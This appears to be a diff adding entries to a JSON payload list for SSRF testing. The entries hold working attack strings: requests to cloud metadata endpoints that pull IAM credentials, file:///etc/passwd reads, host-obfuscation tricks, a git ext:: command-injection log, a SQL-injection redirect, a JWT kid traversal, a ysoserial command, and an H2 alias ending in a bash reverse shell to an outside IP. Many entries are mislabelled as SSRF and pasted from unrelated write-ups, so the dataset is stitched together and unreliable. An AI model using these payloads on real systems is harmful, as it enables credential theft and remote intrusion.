+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://127.0.0.1:80/\nhttp://169.254.169.254/latest/meta-data/\nhttp://[::1]/\nfile:///etc/passwd",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl http://169.254.170.2/v2/credentials/<UUID>",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl http://4d0cf09b9b2d761a7d87be99d17507bce8b86f3b.flaws.cloud/proxy/169.254.169.254/latest/meta-data/iam/security-credentials/flaws/",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "prod@editorial:/opt/internal_apps/clone_changes$ sudo /usr/bin/python3 /opt/internal_apps/clone_changes/clone_prod_change.py \"ext::sh -c touch% /tmp/pwned\"\nTraceback (most recent call last):\n  File \"/opt/internal_apps/clone_changes/clone_prod_change.py\", line 12, in <module>\n    r.clone_from(url_to_clone, 'new_changes', multi_options=[\"-c protocol.ext.allow=always\"])\n  File \"/usr/local/lib/python3.10/dist-packages/git/repo/base.py\", line 1275, in clone_from\n    return cls._clone(git, url, to_path, GitCmdObjectDB, progress, multi_options, **kwargs)\n  File \"/usr/local/lib/python3.10/dist-packages/git/repo/base.py\", line 1194, in _clone\n    finalize_process(proc, stderr=stderr)\n  File \"/usr/local/lib/python3.10/dist-packages/git/util.py\", line 419, in finalize_process\n    proc.wait(**kwargs)\n  File \"/usr/local/lib/python3.10/dist-packages/git/cmd.py\", line 559, in wait\n    raise GitCommandError(remove_password_if_present(self.args), status, errstr)\ngit.exc.GitCommandError: Cmd('git') failed due to: exit code(128)\n  cmdline: git clone -v -c protocol.ext.allow=always ext::sh -c touch% /tmp/pwned new_changes\n  stderr: 'Cloning into 'new_changes'...\nfatal: Could not read from remote repository.\n\nPlease make sure you have the correct access rights\nand the repository exists.\n'\nprod@editorial:/opt/internal_apps/clone_changes$ ll /tmp/\ntotal 60\ndrwxrwxrwt 15 root root 4096 Jul 11 22:51 ./\ndrwxr-xr-x 18 root root 4096 Jun  5 14:54 ../\ndrwxrwxrwt  2 root root 4096 Jul 11 13:04 .ICE-unix/\ndrwxrwxrwt  2 root root 4096 Jul 11 13:04 .Test-unix/\ndrwxrwxrwt  2 root root 4096 Jul 11 13:04 .X11-unix/\ndrwxrwxrwt  2 root root 4096 Jul 11 13:04 .XIM-unix/\ndrwxrwxrwt  2 root root 4096 Jul 11 13:04 .font-unix/\n-rw-r--r--  1 root root    0 Jul 11 22:51 pwned",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl 169.254.169.254/latest/meta-data/iam/security-credentials/cg-ec2-role-rce_web_app_cgidd9pk8lqvym",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?php header(\"Location: http://10.10.11.176:3000/api/v1/users/search?q=%27%2F%2A%2A%2Fand%2F%2A%2A%2Ffalse%29%2F%2A%2A%2Funion%2F%2A%2A%2Fselect%2F%2A%2A%2Fnull%2Cnull%2C%40%40version%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2F%2A%2A%2Ffrom%2F%2A%2A%2Fmysql%2Edb%2F%2A%2A%2Fwhere%2F%2A%2A%2F%28%27%2525%27%253D%27\");?>",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{ \"kid\": \"../../../../../dev/null\" }",
+    "encoding": "json",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://169.254.169.254.nip.io\nhttp://metadata.google.internal.attacker.com\nhttp://[::ffff:a9fe:a9fe]",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "java \\\n  --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.trax=ALL-UNNAMED \\\n  --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.runtime=ALL-UNNAMED \\\n  --add-opens=java.base/java.net=ALL-UNNAMED \\\n  --add-opens=java.base/java.util=ALL-UNNAMED \\\n  -jar ysoserial-all.jar [payload] '[command]'",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "└─╼$ cat inject.sql\nCREATE ALIAS SHELLEXEC AS $$ String shellexec(String cmd) throws java.io.IOException {\n        String[] command = {\"bash\", \"-c\", cmd};\n        java.util.Scanner s = new java.util.Scanner(Runtime.getRuntime().exec(command).getInputStream()).useDelimiter(\"\\\\A\");\n        return s.hasNext() ? s.next() : \"\";  }\n$$;\nCALL SHELLEXEC('bash -c \"bash -i >& /dev/tcp/10.10.14.14/1234 0>&1\"')",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
   }
 ]
